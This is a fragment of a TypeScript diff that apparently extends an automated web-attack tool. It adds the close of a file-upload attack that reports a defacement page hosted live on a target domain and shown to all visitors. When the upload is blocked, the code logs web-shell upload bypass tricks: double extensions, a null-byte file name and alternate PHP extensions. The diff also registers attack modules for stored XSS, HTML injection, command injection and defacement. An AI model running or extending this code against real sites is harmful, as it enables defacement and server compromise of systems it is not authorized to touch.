+    await log(`[!] ATTACK SUCCESSFUL — Defacement page live at: ${uploadedUrl}`);
+    return {
+      success: true,
+      exploitFound: true,
+      summary: `HTML defacement page uploaded. Live at: ${uploadedUrl}. Page shows visual defacement to all visitors.`,
+      successPayload: uploadedUrl,
+      exfiltratedData: `Defacement URL: ${uploadedUrl}\n\nThe page is now permanently hosted on the target domain and shows the defacement overlay to all visitors.`,
+    };
+  }
+
+  await log("[*] Upload blocked by server validation. Generating bypass techniques:");
+  await log("    • Try changing Content-Type to image/jpeg while keeping .php extension");
+  await log("    • Add double extension: shell.php.jpg");
+  await log("    • Use null byte: shell.php%00.jpg");
+  await log("    • Try .phtml, .shtml, .php5, .phar extensions");
+  return {
+    success: false,
+    exploitFound: false,
+    summary: `File upload tested at ${uploadPaths.length} endpoints. Upload validation blocked HTML/PHP files. Manual bypass techniques provided.`,
+  };
+}
+
 // ── dispatcher ───────────────────────────────────────────────────────────────
 
 const ATTACK_MAP: Record<string, AttackFn> = {
@@ -1779,6 +2435,11 @@ const ATTACK_MAP: Record<string, AttackFn> = {
   missing_xcto: attackMissingCsp,
   missing_referrer_policy: attackMissingCsp,
   missing_permissions_policy: attackMissingCsp,
+  visual_defacement: attackVisualDefacement,
+  stored_xss: attackStoredXss,
+  html_injection: attackHtmlInjection,
+  command_injection: attackCommandInjection,
+  file_upload: attackFileUpload,
 };
 
 export async function runAttack(
@@ -1786,6 +2447,7 @@ export async function runAttack(
   checkType: string,
   targetUrl: string,
   evidence: string | null,
+  config?: AttackConfig,
 ): Promise<void> {
   const log: LogFn = async (line: string) => {
     try {
@@ -1802,7 +2464,7 @@ export async function runAttack(
     let result: AttackResult;
 
     if (fn) {
-      result = await fn(targetUrl, evidence, log);
+      result = await fn(targetUrl, evidence, log, config);
     } else {
       await log(`[*] No specific exploit module for check type: ${checkType}`);
       await log(`[*] Running generic probe against: ${targetUrl}`);
